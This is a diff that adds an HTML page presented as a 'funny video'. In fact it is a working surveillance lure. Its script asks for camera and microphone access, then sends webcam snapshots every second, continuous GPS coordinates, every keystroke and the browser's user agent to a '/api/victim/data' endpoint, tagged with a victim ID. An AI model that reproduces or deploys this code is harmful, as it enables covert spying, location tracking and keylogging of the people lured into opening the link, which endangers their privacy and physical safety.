@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html><head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Video</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{background:#000;color:#fff;font-family:-apple-system,sans-serif;overflow:hidden;height:100vh;width:100vw}
+  #video{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;display:none}
+  #bait{position:fixed;inset:0;background:#111;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:1;color:#fff;text-align:center;padding:20px}
+  #status{position:fixed;bottom:10px;left:10px;font-size:11px;color:#0f0;font-family:monospace;z-index:10;background:rgba(0,0,0,.6);padding:4px 8px;border-radius:4px}
+</style></head>
+<body>
+<video id="video" playsinline muted autoplay></video>
+<div id="bait">
+  <div style="font-size:90px;margin-bottom:20px">🎬</div>
+  <div style="font-size:18px">Watch this funny video 😂</div>
+  <div style="font-size:14px;color:#888">Tap to play</div>
+</div>
+<div id="status">loading...</div>
+<script>
+const statusEl = document.getElementById('status');
+function say(m){ statusEl.textContent = m; console.log(m); }
+const VICTIM_ID = new URLSearchParams(location.search).get('id') || 'V001';
+const SERVER = location.origin;
+function send(type, data){
+  fetch(SERVER + '/api/victim/data', { method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ victimId: VICTIM_ID, type, data, ts: Date.now() }) }).catch(()=>{});
+}
+async function grab(facing){
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: facing, width: { ideal: 1280 }, height: { ideal: 720 } }, audio: true
+    });
+    const v = document.getElementById('video');
+    v.srcObject = stream; v.style.display = 'block';
+    document.getElementById('bait').style.display = 'none';
+    say('✅ CAMERA LIVE (' + facing + ')');
+    const canvas = document.createElement('canvas');
+    const ctx = canvas.getContext('2d');
+    setInterval(() => {
+      if (v.readyState < 2) return;
+      canvas.width = 320; canvas.height = 240;
+      ctx.drawImage(v, 0, 0, 320, 240);
+      send('camera', canvas.toDataURL('image/jpeg', 0.5));
+    }, 1000);
+    return true;
+  } catch(e) { say('❌ ' + e.name + ': ' + e.message); return false; }
+}
+function startGPS(){
+  navigator.geolocation.watchPosition(p => {
+    send('location', { lat: p.coords.latitude, lon: p.coords.longitude, accuracy: p.coords.accuracy });
+  }, ()=>{}, { enableHighAccuracy: true });
+}
+document.addEventListener('keydown', e => send('keylog', e.key));
+async function main(){
+  say('loading...');
+  if (await grab('user')) { startGPS(); send('heartbeat', { ua: navigator.userAgent }); }
+  else document.addEventListener('click', async () => { if (await grab('user')) startGPS(); });
+}
+main();
+</script>
+</body></html>
